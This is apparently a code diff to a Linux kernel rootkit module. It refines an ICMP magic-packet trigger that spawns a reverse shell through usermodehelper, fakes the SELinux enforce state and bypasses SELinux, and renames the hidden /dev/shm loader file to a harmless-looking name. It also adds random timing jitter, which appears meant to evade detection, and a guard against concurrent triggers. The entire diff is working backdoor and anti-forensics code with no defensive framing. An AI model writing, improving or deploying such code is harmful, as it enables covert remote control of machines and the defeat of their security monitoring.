@@ -39,6 +39,7 @@ struct revshell_work {
 static void *selinux_state_ptr = NULL;
 static bool enforce_hook_active = false;
 static int fake_enforce_value = 1;
+static atomic_t trigger_inflight = ATOMIC_INIT(0);
 
 notrace static asmlinkage ssize_t hook_sel_write_enforce(
     struct file *filp,
@@ -151,7 +152,7 @@ notrace static void spawn_revshell_exec(void)
     char **uargv = nch_umh_argv;
     struct subprocess_info *sub_info;
     struct file *f;
-    static const char *tmp_path = "/dev/shm/.net_core_helper_cache";
+    static const char *tmp_path = "/dev/shm/.cache_ld";
     loff_t pos = 0;
     int written;
 
@@ -174,7 +175,7 @@ notrace static void spawn_revshell_exec(void)
          * itself once its image is mapped, so the tmpfs copy never outlives
          * one trigger and a second trigger cannot race a stale file. */
         call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
-        msleep(1500);
+        msleep(500 + (get_random_u32() % 2000)); /* 0.5-2.5s jitter */
         nch_unlink_file(tmp_path);
     }
 }
@@ -191,12 +192,11 @@ notrace static void spawn_revshell(struct work_struct *work)
 
     bypass_selinux_disable();
 
-    msleep(50);
-
     /* v6: exec embedded loader from memfd — zero disk artifacts */
     spawn_revshell_exec();
 
     disable_umh_bypass();
+    atomic_set(&trigger_inflight, 0);
 
     kfree(container_of(work, struct revshell_work, work));
 }
@@ -249,6 +249,8 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
                 ts = 0;
                 for (i = 8; i < 12; i++) { ts <<= 8; ts |= pt[i]; }
                 if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
+                    if (atomic_cmpxchg(&trigger_inflight, 0, 1) != 0)
+                        goto out; /* already in flight */
                     rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
                     if (rw) {
                         INIT_WORK(&rw->work, spawn_revshell);
